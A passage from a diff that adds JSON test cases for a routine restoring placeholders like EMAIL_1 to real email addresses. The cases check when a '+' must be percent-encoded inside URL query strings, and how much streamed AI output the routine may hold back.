+        "//x?)&=EMAIL_1",
+        "//x?*&=EMAIL_1",
+        "//x?,$&=EMAIL_1",
+        "//x?,&b!&=EMAIL_1",
+        "//x?,&b$[=EMAIL_1",
+        "//x?,&b(&=EMAIL_1",
+        "//x?,&b)&=EMAIL_1",
+        "//x?,&b*&=EMAIL_1",
+        "//x?,&b,&=EMAIL_1",
+        "//x?,&b//y?EMAIL_1",
+        "//x?,&b;&=EMAIL_1",
+        "//x?,&b][=EMAIL_1",
+        "//x?,&b^&=EMAIL_1",
+        "//x?,&b{&=EMAIL_1",
+        "//x?,&b|&=EMAIL_1",
+        "//x?,&b}&=EMAIL_1",
+        "//x?,&bö&=EMAIL_1",
+        "//x?,//y?EMAIL_1",
+        "//x?,;&=EMAIL_1",
+        "//x?,=&=EMAIL_1",
+        "//x?,??=EMAIL_1",
+        "//x?,[&=EMAIL_1",
+        "//x?,]&=EMAIL_1",
+        "//x?//y&=EMAIL_1",
+        "//x?//y?EMAIL_1",
+        "//x?//y[=EMAIL_1",
+        "//x?;&=EMAIL_1",
+        "//x??[=EMAIL_1",
+        "//x?]&=EMAIL_1",
+        "//x?]?=EMAIL_1",
+        "//x?^&=EMAIL_1",
+        "//x?b=!&=EMAIL_1",
+        "//x?b=$&=EMAIL_1",
+        "//x?b=&EMAIL_1",
+        "//x?b=&[=EMAIL_1",
+        "//x?b=(&=EMAIL_1",
+        "//x?b=)&=EMAIL_1",
+        "//x?b=*&=EMAIL_1",
+        "//x?b=,&=EMAIL_1",
+        "//x?b=//y&=EMAIL_1",
+        "//x?b=//y?=EMAIL_1",
+        "//x?b=//y?EMAIL_1",
+        "//x?b=;&=EMAIL_1",
+        "//x?b=[&=EMAIL_1",
+        "//x?b=]&=EMAIL_1",
+        "//x?b=^&=EMAIL_1",
+        "//x?b={&=EMAIL_1",
+        "//x?b=|&=EMAIL_1",
+        "//x?b=}&=EMAIL_1",
+        "//x?b=ö&=EMAIL_1",
+        "//x?{&=EMAIL_1",
+        "//x?|&=EMAIL_1",
+        "//x?}&=EMAIL_1",
+        "//x?ö&=EMAIL_1",
+        "//x[?=EMAIL_1",
+        "//x]?=EMAIL_1",
+        "//x^?=EMAIL_1",
+        "//x{?=EMAIL_1",
+        "//x|?=EMAIL_1",
+        "//x}?=EMAIL_1",
+        "//xö?=EMAIL_1"
+      ],
+      "writes": "jane%2Borders@example.com"
+    },
+    {
+      "name": "the query's table, cell by cell: +",
+      "why": "One short text for each cell of the table in cases/README.md: a wrong cell changes at least one of them.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "//x!&=EMAIL_1",
+        "//x!?EMAIL_1",
+        "//x\"?=EMAIL_1",
+        "//x$&=EMAIL_1",
+        "//x$?EMAIL_1",
+        "//x$[=EMAIL_1",
+        "//x'?=EMAIL_1",
+        "//x(&=EMAIL_1",
+        "//x(?EMAIL_1",
+        "//x)&=EMAIL_1",
+        "//x)?EMAIL_1",
+        "//x*&=EMAIL_1",
+        "//x*?EMAIL_1",
+        "//x,\"?=EMAIL_1",
+        "//x,$&=EMAIL_1",
+        "//x,$?EMAIL_1",
+        "//x,&&=EMAIL_1",
+        "//x,&?EMAIL_1",
+        "//x,'?=EMAIL_1",
+        "//x,//y=EMAIL_1",
+        "//x,;&=EMAIL_1",
+        "//x,;?EMAIL_1",
+        "//x,<?=EMAIL_1",
+        "//x,=&=EMAIL_1",
+        "//x,=?EMAIL_1",
+        "//x,>?=EMAIL_1",
+        "//x,[&=EMAIL_1",
+        "//x,[?EMAIL_1",
+        "//x,]&=EMAIL_1",
+        "//x,]?EMAIL_1",
+        "//x//y&=EMAIL_1",
+        "//x;&=EMAIL_1",
+        "//x;?EMAIL_1",
+        "//x>?=EMAIL_1",
+        "//x?!=EMAIL_1",
+        "//x?\"?=EMAIL_1",
+        "//x?$EMAIL_1",
+        "//x?'?=EMAIL_1",
+        "//x?(=EMAIL_1",
+        "//x?)=EMAIL_1",
+        "//x?*=EMAIL_1",
+        "//x?,\"?=EMAIL_1",
+        "//x?,$=EMAIL_1",
+        "//x?,&b!=EMAIL_1",
+        "//x?,&b\"?=EMAIL_1",
+        "//x?,&b$EMAIL_1",
+        "//x?,&b&EMAIL_1",
+        "//x?,&b'?=EMAIL_1",
+        "//x?,&b(=EMAIL_1",
+        "//x?,&b)=EMAIL_1",
+        "//x?,&b*=EMAIL_1",
+        "//x?,&b,=EMAIL_1",
+        "//x?,&b//y=EMAIL_1",
+        "//x?,&b;=EMAIL_1",
+        "//x?,&b<?=EMAIL_1",
+        "//x?,&b=[=EMAIL_1",
+        "//x?,&b>?=EMAIL_1",
+        "//x?,&b[EMAIL_1",
+        "//x?,&b\\?=EMAIL_1",
+        "//x?,&b]EMAIL_1",
+        "//x?,&b^=EMAIL_1",
+        "//x?,&b`?=EMAIL_1",
+        "//x?,&b{=EMAIL_1",
+        "//x?,&b|=EMAIL_1",
+        "//x?,&b}=EMAIL_1",
+        "//x?,&bö=EMAIL_1",
+        "//x?,'?=EMAIL_1",
+        "//x?,//y=EMAIL_1",
+        "//x?,;=EMAIL_1",
+        "//x?,<&=EMAIL_1",
+        "//x?,==EMAIL_1",
+        "//x?,>?=EMAIL_1",
+        "//x?,??EMAIL_1",
+        "//x?,]=EMAIL_1",
+        "//x?;=EMAIL_1",
+        "//x?<?=EMAIL_1",
+        "//x?>?=EMAIL_1",
+        "//x?[EMAIL_1",
+        "//x?\\?=EMAIL_1",
+        "//x?]=EMAIL_1",
+        "//x?^=EMAIL_1",
+        "//x?`?=EMAIL_1",
+        "//x?b=!=EMAIL_1",
+        "//x?b=\"?=EMAIL_1",
+        "//x?b=$=EMAIL_1",
+        "//x?b='?=EMAIL_1",
+        "//x?b=(=EMAIL_1",
+        "//x?b=)=EMAIL_1",
+        "//x?b=*=EMAIL_1",
+        "//x?b=,=EMAIL_1",
+        "//x?b=//y[=EMAIL_1",
+        "//x?b=;=EMAIL_1",
+        "//x?b=<?=EMAIL_1",
+        "//x?b==[=EMAIL_1",
+        "//x?b=>?=EMAIL_1",
+        "//x?b=?[=EMAIL_1",
+        "//x?b=[[=EMAIL_1",
+        "//x?b=\\?=EMAIL_1",
+        "//x?b=]=EMAIL_1",
+        "//x?b=^=EMAIL_1",
+        "//x?b=`?=EMAIL_1",
+        "//x?b={=EMAIL_1",
+        "//x?b=|=EMAIL_1",
+        "//x?b=}=EMAIL_1",
+        "//x?b=ö=EMAIL_1",
+        "//x?{=EMAIL_1",
+        "//x?|=EMAIL_1",
+        "//x?}=EMAIL_1",
+        "//x?ö=EMAIL_1",
+        "//x[&=EMAIL_1",
+        "//x[?EMAIL_1",
+        "//x\\?=EMAIL_1",
+        "//x]&=EMAIL_1",
+        "//x]?EMAIL_1",
+        "//x^&=EMAIL_1",
+        "//x^?EMAIL_1",
+        "//x`?=EMAIL_1",
+        "//x{&=EMAIL_1",
+        "//x{?EMAIL_1",
+        "//x|&=EMAIL_1",
+        "//x|?EMAIL_1",
+        "//x}&=EMAIL_1",
+        "//x}?EMAIL_1",
+        "//xö&=EMAIL_1",
+        "//xö?EMAIL_1",
+        "x !?=EMAIL_1",
+        "x \"?=EMAIL_1",
+        "x $?=EMAIL_1",
+        "x &?=EMAIL_1",
+        "x '?=EMAIL_1",
+        "x (?=EMAIL_1",
+        "x )?=EMAIL_1",
+        "x *?=EMAIL_1",
+        "x ,?=EMAIL_1",
+        "x ;?=EMAIL_1",
+        "x <?=EMAIL_1",
+        "x =?=EMAIL_1",
+        "x >?=EMAIL_1",
+        "x ??=EMAIL_1",
+        "x [?=EMAIL_1",
+        "x \\?=EMAIL_1",
+        "x ]?=EMAIL_1",
+        "x ^?=EMAIL_1",
+        "x `?=EMAIL_1",
+        "x {?=EMAIL_1",
+        "x |?=EMAIL_1",
+        "x }?=EMAIL_1",
+        "x ö?=EMAIL_1"
+      ],
+      "writes": "jane+orders@example.com"
+    },
+    {
+      "name": "texts behind an address: brackets",
+      "why": "BBCode, a log, a list in a shell. A bracket in a field's value is none of its name, so what follows is no field.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "[x](https://a.example/?a=1)EMAIL_1",
+        "[url=https://a.example/?ref=7]Jane[/url][email=EMAIL_1]Jane[/email]",
+        "[url]https://a.example/?ref=7[/url][email=EMAIL_1]",
+        "[url=https://a.example/?page]Jane[/url][email=EMAIL_1]",
+        "[referer=https://a.example/?ref=7][from=EMAIL_1]",
+        "owner[https://a.example/?ref=7]=EMAIL_1",
+        "['https://a.example/?a=1','EMAIL_1']",
+        "https://a.example/?a=1[email=EMAIL_1]",
+        "[url=https://shop.example/?f[a]=7][user=EMAIL_1]"
+      ],
+      "writes": "jane+orders@example.com"
+    },
+    {
+      "name": "texts behind an address: a sign, and no &name= behind it",
+      "why": "A cell of a CSV, a table, JSON, a mail. The second address of a list and one behind a space look the same, so they stay, too.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "https://a.example/u/EMAIL_1",
+        "https://a.example/,EMAIL_1",
+        "https://a.example/?a=1,EMAIL_1",
+        "https://a.example/?a=1;EMAIL_1",
+        "https://a.example/?a=1,email=EMAIL_1",
+        "id,https://a.example/?ref=7,Jane,EMAIL_1",
+        "https://a.example/?ref=7;Jane;EMAIL_1",
+        "{url:https://a.example/?a=1,mail:EMAIL_1}",
+        "https://a.example/?a=1&nbsp;EMAIL_1",
+        "https://a.example/?a=1&quot;,&quot;email&quot;:&quot;EMAIL_1",
+        "https://a.example/?a=1\uff0cEMAIL_1",
+        "https://a.example/?a=1\u3002\u90ae\u7bb1\uff1aEMAIL_1",
+        "mailto:EMAIL_1?subject=x",
+        "mailto:?cc=EMAIL_1",
+        "email=EMAIL_1&x=1",
+        "https://a.example/?a=1|email=EMAIL_1",
+        "https://a.example/?a=1}},{{EMAIL_1",
+        "https://a.example,EMAIL_1",
+        "https://a.example/?a=1(EMAIL_1)",
+        "https://a.example/?a=1!EMAIL_1",
+        "https://shop.example/?to=x@y.example,EMAIL_1"
+      ],
+      "writes": "jane+orders@example.com"
+    },
+    {
+      "name": "texts behind an address: a space, a quote or an angle bracket",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "texts": [
+        "https://a.example/?a=1\tEMAIL_1",
+        "| https://a.example/?a=1|EMAIL_1 |",
+        "{\"url\":\"https://a.example/?a=1\",\"mail\":\"EMAIL_1\"}",
+        "{\\\"url\\\":\\\"https://a.example/?a=1\\\",\\\"mail\\\":\\\"EMAIL_1\\\"}",
+        "<a href=\"https://a.example/?a=1\">EMAIL_1</a>",
+        "<a href=https://a.example/?a=1>EMAIL_1</a>",
+        "&lt;a href=&quot;https://a.example/?a=1&quot;&gt;EMAIL_1&lt;/a&gt;",
+        "\\url{https://a.example/?a=1}EMAIL_1",
+        "<https://a.example/?a=1|link>EMAIL_1",
+        "<https://a.example/?a=1>EMAIL_1",
+        "https://a.example/?a=1 email=EMAIL_1",
+        "https://a.example/?a=1\nemail=EMAIL_1",
+        "url: https://a.example/?a=1\nmail: EMAIL_1",
+        "`https://a.example/?a=1`EMAIL_1",
+        "https://a.example/?a=1) to=EMAIL_1",
+        "see https://a.example/?a=1, EMAIL_1",
+        "https://a.example/?a=1\",\"EMAIL_1",
+        "https://shop.example?$filter=mail eq 'EMAIL_1'"
+      ],
+      "writes": "jane+orders@example.com"
+    },
+    {
+      "name": "a name and a value of a field, step by step",
+      "why": "A ? in a value is a part of it, an address in it too. A bracket or a $ in a value ends it.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a=1?EMAIL_1 //x?//y/EMAIL_1 //x?a=//y/EMAIL_1 //x?a&b=EMAIL_1 //x?f[a]=7]=EMAIL_1 //x?f[a]=7$b=EMAIL_1 //x?a]b=EMAIL_1 //x?[a$b]=EMAIL_1",
+      "gives": "//x?a=1?jane%2Borders@example.com //x?//y/jane%2Borders@example.com //x?a=//y/jane%2Borders@example.com //x?a&b=jane%2Borders@example.com //x?f[a]=7]=jane+orders@example.com //x?f[a]=7$b=jane+orders@example.com //x?a]b=jane+orders@example.com //x?[a$b]=jane%2Borders@example.com"
+    },
+    {
+      "name": "a new field needs its =",
+      "why": "Without it, it can be the text behind an address: a company, a question.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a,b&EMAIL_1 //x/a,b?EMAIL_1 //x?a,b=EMAIL_1 //x?a[EMAIL_1]=EMAIL_1 //x?a,b[c]=EMAIL_1 //x,b&c=EMAIL_1",
+      "gives": "//x?a,b&jane+orders@example.com //x/a,b?jane+orders@example.com //x?a,b=jane+orders@example.com //x?a[jane+orders@example.com]=jane%2Borders@example.com //x?a,b[c]=jane+orders@example.com //x,b&c=jane+orders@example.com"
+    },
+    {
+      "name": "what ends a query ends it between & and = too",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a,& b=EMAIL_1 //x?a,&b\"=EMAIL_1 //x?a,&b'=EMAIL_1 //x?a,&b<=EMAIL_1 //x?a,&b>=EMAIL_1 //x?a,&b`=EMAIL_1 //x?a,&b\\=EMAIL_1",
+      "gives": "//x?a,& b=jane+orders@example.com //x?a,&b\"=jane+orders@example.com //x?a,&b'=jane+orders@example.com //x?a,&b<=jane+orders@example.com //x?a,&b>=jane+orders@example.com //x?a,&b`=jane+orders@example.com //x?a,&b\\=jane+orders@example.com"
+    },
+    {
+      "name": "no new field leads back from outside of an address",
+      "why": "A quote, an angle bracket, a backtick, a backslash and a space stand in no address, so the address is over.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a &b=EMAIL_1 //x?a\"&b=EMAIL_1 //x?a'&b=EMAIL_1 //x?a<&b=EMAIL_1 //x?a>&b=EMAIL_1 //x?a`&b=EMAIL_1 //x?a\\&b=EMAIL_1 //x,a\n?b=EMAIL_1",
+      "gives": "//x?a &b=jane+orders@example.com //x?a\"&b=jane+orders@example.com //x?a'&b=jane+orders@example.com //x?a<&b=jane+orders@example.com //x?a>&b=jane+orders@example.com //x?a`&b=jane+orders@example.com //x?a\\&b=jane+orders@example.com //x,a\n?b=jane+orders@example.com"
+    },
+    {
+      "name": "an address behind another sign begins anew",
+      "why": "Its path is no query, whatever came before; within a query it is.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a,//y/EMAIL_1?EMAIL_1 //x,//y?EMAIL_1 //x?a[//y/EMAIL_1",
+      "gives": "//x?a,//y/jane+orders@example.com?jane%2Borders@example.com //x,//y?jane%2Borders@example.com //x?a[//y/jane+orders@example.com"
+    },
+    {
+      "name": "a CSV with semicolons, with tabs, and a table in Markdown",
+      "why": "No cell begins with a new field of the address before it.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "Jane;https://crm.example/u?a=1;EMAIL_1;b=2\nBob\thttps://crm.example/u?a=1\tEMAIL_1\n|https://crm.example/u?a=1|EMAIL_1|",
+      "gives": "Jane;https://crm.example/u?a=1;jane+orders@example.com;b=2\nBob\thttps://crm.example/u?a=1\tjane+orders@example.com\n|https://crm.example/u?a=1|jane+orders@example.com|"
+    },
+    {
+      "name": "a link in Markdown, and JSON in a text",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "[x](https://crm.example/u?a=1),EMAIL_1 [EMAIL_1](https://crm.example/u) use {\"u\":\"https://crm.example/u?a=1\",\"to\":\"EMAIL_1\"}",
+      "gives": "[x](https://crm.example/u?a=1),jane+orders@example.com [jane+orders@example.com](https://crm.example/u) use {\"u\":\"https://crm.example/u?a=1\",\"to\":\"jane+orders@example.com\"}"
+    },
+    {
+      "name": "a + in an address that begins behind a sign",
+      "why": "What ended the one before it says nothing about the next.",
+      "values": { "EMAIL_1": "jane+orders@example.com" },
+      "not_in_links": [],
+      "text": "//x?a,https://shop.example?EMAIL_1 (https://shop.example?EMAIL_1)//x?EMAIL_1",
+      "gives": "//x?a,https://shop.example?jane%2Borders@example.com (https://shop.example?jane%2Borders@example.com)//x?jane%2Borders@example.com"
+    }
+  ],
+  "streams": [
+    {
+      "name": "what is certain comes out at once",
+      "why": "Whoever reads along must not wait for the end. Only the word at the end of a piece may still become a name.",
+      "values": { "EMAIL_1": "a@b.com" },
+      "pieces": ["Hello Ja", "ne, I wrote ", "to EMA", "IL_1", ". Any", "thing else?"],
+      "gives": "Hello Jane, I wrote to a@b.com. Anything else?",
+      "holds_at_most": 7
+    },
+    {
+      "name": "a stream holds back at most 300 characters",
+      "why": "An AI can write a word without an end, a picture in base64 for example.",
+      "values": { "EMAIL_1": "a@b.com" },
+      "pieces": [
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",
+        " EMAIL_1"
+      ],
+      "gives": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA a@b.com",
+      "holds_at_most": 300
+    },
+    {
+      "name": "signs without an end are not held back either",
+      "values": { "EMAIL_1": "a@b.com" },
+      "pieces": [
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n",
+        "EMAIL_1."
+      ],
+      "gives": "%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\\n%41\